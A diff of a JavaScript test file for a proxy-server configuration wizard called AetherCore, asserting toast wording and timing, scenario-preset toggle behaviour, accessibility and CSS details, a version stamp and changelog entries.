+assert.ok(v213UiSrc.includes("AetherCore.toast('搭载此协议先到第一页绑定域名', true)"), 'Naive lock toast must use the new exact wording');
+assert.ok(!v213UiSrc.includes('搭载此协议需要先到TLS证书管理选真证书再回来勾选此协议。'), 'Naive lock toast old wording must be gone');
+// (2) Shared toast duration stays at the original 2400ms.
+const v213UtilsSrc = fs.readFileSync(path.join(JS_DIR, 'utils.js'), 'utf8');
+const v213ToastMs = Number((v213UtilsSrc.match(/_toastTimer = setTimeout\(function\(\) \{ el\.classList\.add\('hidden'\); \}, (\d+)\)/) || [])[1]);
+assert.equal(v213ToastMs, 2400, 'toast display time must stay at the original 2400ms');
+// (3) Scenario presets toggle like protocol nodes: clicking the selected
+// card deselects it and clears only the selection state. Settings the
+// preset applied — and edits made afterwards — must survive deselect.
+AC.state = AC.defaultState();
+AC.state.serverIp = '203.0.113.10';
+assert.equal(AC.togglePreset('ai_warp'), 'selected', 'first scenario click must select the preset');
+assert.equal(AC.state.preset, 'ai_warp', 'selected scenario must be recorded in state');
+assert.equal(AC.state.features.warp.enabled, true, 'ai_warp preset must apply WARP');
+AC.state.selectedProtocols.push('xr-trojan');
+AC.state.protoConfig['xr-vless-reality'].port = 8444;
+AC.state.features.warp.mode = 'all';
+AC.state.features.argo.enabled = true;
+const v213BeforeDeselect = JSON.stringify({
+  selectedProtocols: AC.state.selectedProtocols,
+  protoConfig: AC.state.protoConfig,
+  features: AC.state.features,
+  serverIp: AC.state.serverIp,
+});
+assert.equal(AC.togglePreset('ai_warp'), 'deselected', 'clicking the selected scenario again must deselect it');
+assert.equal(AC.state.preset, '', 'deselect must clear the scenario selection state');
+assert.equal(JSON.stringify({
+  selectedProtocols: AC.state.selectedProtocols,
+  protoConfig: AC.state.protoConfig,
+  features: AC.state.features,
+  serverIp: AC.state.serverIp,
+}), v213BeforeDeselect, 'deselect must preserve applied settings and later edits');
+assert.equal(AC.togglePreset('ai_warp'), 'selected', 'clicking a deselected scenario must reselect it');
+assert.equal(AC.state.preset, 'ai_warp', 'reselect must record the scenario again');
+assert.deepEqual(AC.state.selectedProtocols, AC.presets.ai_warp.selectedProtocols, 'reselect must re-apply the preset protocols');
+assert.equal(AC.state.features.warp.mode, 'selective', 'reselect must re-apply the preset WARP mode');
+assert.equal(AC.togglePreset('stealth'), 'selected', 'clicking a different scenario must switch to it');
+assert.equal(AC.state.preset, 'stealth', 'switching scenario must record the new preset');
+assert.equal(AC.state.features.warp.enabled, false, 'switching scenario must apply the new preset');
+assert.equal(AC.togglePreset('no-such-preset'), false, 'unknown scenario must be rejected');
+assert.equal(AC.state.preset, 'stealth', 'unknown scenario must not clear the current selection');
+const v213AppSrc = fs.readFileSync(path.join(JS_DIR, 'app.js'), 'utf8');
+assert.ok(v213AppSrc.includes('AetherCore.togglePreset(card.dataset.preset)'), 'preset cards must use the toggle handler');
+assert.ok(v213AppSrc.includes('已取消模板：'), 'deselecting a scenario must toast the cancellation');
+assert.ok(v213UiSrc.includes("btn.setAttribute('aria-pressed', presetActive ? 'true' : 'false')"), 'preset cards must expose aria-pressed with the active state');
+assert.equal((v209Index.match(/class="preset-check"/g) || []).length, 4, 'each scenario card must carry a check box like protocol nodes');
+const v213CssSrc = fs.readFileSync(path.join(ROOT, 'web/css/components.css'), 'utf8');
+assert.ok(v213CssSrc.includes('.preset-check {'), 'preset check box style must exist');
+assert.ok(v213CssSrc.includes('.preset-card.active .preset-check'), 'active scenario must fill its check box');
+// Bookkeeping: stamp and changelog.
+assert.ok(v209Index.includes('?v=1.5.33'), 'wizard cache stamp must be ?v=1.5.33');
+assert.ok(!v209Index.includes('?v=1.5.32'), 'no stale ?v=1.5.32 reference may remain');
+assert.ok(v203Unreleased.includes('反向导入三道闸门，别人的指令导不进来 (v20.13)'), 'Unreleased section must record the v20.13 import-gates item');
+assert.ok(v203Unreleased.includes('Socks5 留着但加防呆护栏 (v20.13)'), 'Unreleased section must record the v20.13 socks5 item');
+assert.ok(v203Unreleased.includes('切自签/手动证书时停掉 acme.sh 续签 (v20.13)'), 'Unreleased section must record the v20.13 acme-remove item');
+assert.ok(v203Unreleased.includes('场景预设可取消、Naive 提示改字 (v20.13)'), 'Unreleased section must record the v20.13 UI follow-up item');
 console.log('AETHERCORE ALL TESTS PASSED (vx+ax upgrades, zero-emoji UI, 18 protocols, 11 WARP apps, ML-KEM-768, sslip.io, SPDX)');
